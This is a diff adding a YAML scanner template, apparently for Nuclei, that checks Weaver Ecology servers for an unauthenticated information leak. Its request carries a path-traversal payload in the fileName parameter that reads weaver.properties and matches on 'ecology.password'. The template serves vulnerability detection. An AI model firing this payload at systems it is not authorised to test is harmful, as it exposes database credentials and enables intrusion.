@@ -1,0 +1,29 @@
+id: ecology-info-leak
+info:
+  name: Ecology - Information Exposure
+  severity: high
+  tags:
+  - ecology
+  - unauth
+  - misconfig
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/portalTsLogin/utils/getE9DevelopAllNameValue2?fileName=portaldev_%2f%2e%2e%2fweaver%2eproperties'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - ecology.password
+    - ecology.charset
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/plain
+  - type: status
+    status:
+    - 200
